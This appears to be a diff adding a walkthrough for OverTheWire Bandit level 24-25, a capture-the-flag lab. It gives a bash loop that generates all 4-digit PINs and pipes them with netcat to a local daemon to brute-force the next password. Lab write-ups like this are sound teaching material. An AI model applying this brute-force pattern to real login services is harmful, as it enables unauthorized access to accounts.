@@ -1,0 +1,26 @@
+OverTheWire Bandit Level 24-25 Link: https://overthewire.org/wargames/bandit/bandit25.html
+
+Command needed to access the server: ssh bandit24@bandit.labs.overthewire.org -p 2220
+
+Issue at hand: A daemon is listening on port 30002 and will give you the password for bandit25 if given the password for bandit24 and a secret numeric 4-digit pincode. There is no way to retrieve the pincode except by going through all of the 10000 combinations, called brute-forcing.
+As we are sending data to a port, we will be using the "netcat" / "nc" command for this level. However, attempting to brute force the pincode will take a lot of time, so we could make a script that automates it. 
+
+Context: Based on the instructions, we will need to send the current password and the four-digit pincode. 
+Ex: [PASSWORD] 0000
+To quicken the process, we need to make a temporary directory that has the script file. (This is due to the fact that we cannot directly create a file in the home directory.)
+** Command used: mktemp -d ** ## This creates a temporary file with a random name
+** Command used: cd /tmp/tmp.i9pNrZI9p **
+** Command used: nano script.sh ** ## We are creating the script file that we can edit. 
+
+Inside the script.sh file:
+#!/bin/bash
+
+for i in {0000..9999}     # This for-loop will go through every 4-digit combination from 0000 to 9999. 
+do
+	echo "[CURRENT PASSWORD] $i" >> list.txt # Each combination is appended to the list.txt file (We want to append this, so we can try each combination at a time without having to make new files every time.)
+done
+
+** Command used: chmod +x script.sh ** # We want to make the script.sh file executable. 
+** Command used: ./script.sh ** # So we can have the list.txt file with all of the combinations
+** Command used: cat list.txt | nc localhost 30002 ** # We are reading all of the stored combinations from the list.txt file and then sending the information with "nc" from the localhost port to the 30002 port. This will test each combination to see which one will connect.
+After executing this command, it may take a couple of seconds for the system to test each line. Nonetheless, it should automatically get to the correct pin with the password. 
